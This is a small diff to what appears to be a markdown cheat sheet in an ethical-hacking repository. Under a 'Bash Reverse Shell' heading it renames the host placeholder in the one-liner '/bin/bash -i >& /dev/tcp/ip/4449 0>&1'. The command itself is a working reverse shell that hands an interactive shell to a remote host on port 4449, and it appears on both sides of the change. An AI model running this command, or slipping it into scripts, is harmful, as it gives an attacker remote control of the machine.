@@ -5,7 +5,7 @@
 
 ## Bash Reverse Shell
 ```bash
-/bin/bash -i >& /dev/tcp/ip/4449 0>&1
+/bin/bash -i >& /dev/tcp/ip_address/4449 0>&1
 ```
 ![example](https://github.com/bigbulse/Ethical-Hacking/blob/main/eggs.png)
 
